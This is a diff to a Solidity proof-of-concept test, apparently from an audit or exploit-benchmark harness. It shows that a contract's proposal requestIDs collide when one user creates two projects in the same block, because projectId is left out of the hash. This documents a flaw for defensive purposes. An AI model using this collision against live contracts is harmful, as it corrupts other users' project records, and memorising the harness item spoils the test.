@@ -4,38 +4,44 @@ pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 
 contract Exploit_185_L07_r2 is ExhibitHarness {
-    address internal attacker;
+    address private constant USER = address(0xBEEF);
 
-    function _setup() private {
-        attacker = address(0xB0B);
+    function _twoProposals(address user) private returns (bytes32 pid1, bytes32 pid2, bytes32 req1, bytes32 req2) {
+        pid1 = keccak256("L07-project-1");
+        pid2 = keccak256("L07-project-2");
+        string memory recParam = "eyJ0eXBlIjoiREEifQ==";
+        string memory url = "app.crestal.network";
+
+        vm.startPrank(user);
+        req1 = blueprint.createProjectIDAndProposalRequest(pid1, recParam, url);
+        req2 = blueprint.createProjectIDAndProposalRequest(pid2, recParam, url);
+        vm.stopPrank();
     }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_specific_timing", 1);
 
-        _setup();
+        _victim(USER);
+        _attacker(USER);
+        _protocol(address(blueprint));
 
-        bytes32 pid1 = bytes32(uint256(0x1111));
-        bytes32 pid2 = bytes32(uint256(0x2222));
-        string memory recParam = "eyJ0eXBlIjoiREEifQ==";
+        (bytes32 pid1, bytes32 pid2, bytes32 req1, bytes32 req2) = _twoProposals(USER);
 
-        // Two distinct projects, same user, same base64RecParam, same block.timestamp.
-        // requestID = keccak256(timestamp, userAddress, base64RecParam, chainid) -- projectId
-        // and serverURL are NOT part of the salt, so the two requestIDs collide.
-        vm.startPrank(attacker);
-        bytes32 req1 = blueprint.createProjectIDAndProposalRequest(pid1, recParam, "https://a.example");
-        bytes32 req2 = blueprint.createProjectIDAndProposalRequest(pid2, recParam, "https://b.example");
-        vm.stopPrank();
+        assertTrue(req1 != bytes32(0), "first proposal request not created");
+        assertTrue(req2 != bytes32(0), "second proposal request not created");
 
-        assertEq(req1, req2, "requestIDs did not collide");
+        // Same-block, same-user, same-param proposal requests collide because
+        // requestID = keccak256(block.timestamp, userAddress, base64RecParam, chainid)
+        // and does NOT include projectId.
+        assertEq(req1, req2, "proposal requestIDs should collide");
 
         (, bytes32 stored1,) = blueprint.getProjectInfo(pid1);
         (, bytes32 stored2,) = blueprint.getProjectInfo(pid2);
-        assertEq(stored1, stored2, "projects do not share the colliding requestID");
+        assertEq(stored1, stored2, "two distinct projects share one requestID");
         assertEq(stored1, req1, "stored requestID mismatch");
 
-        // Two distinct proposal requests were counted but only one unique requestID exists.
-        assertEq(blueprint.totalProposalRequest(), 2, "totalProposalRequest mismatch");
+        assertEq(blueprint.totalProposalRequest(), 2, "two requests counted but only one unique ID");
     }
 }
+
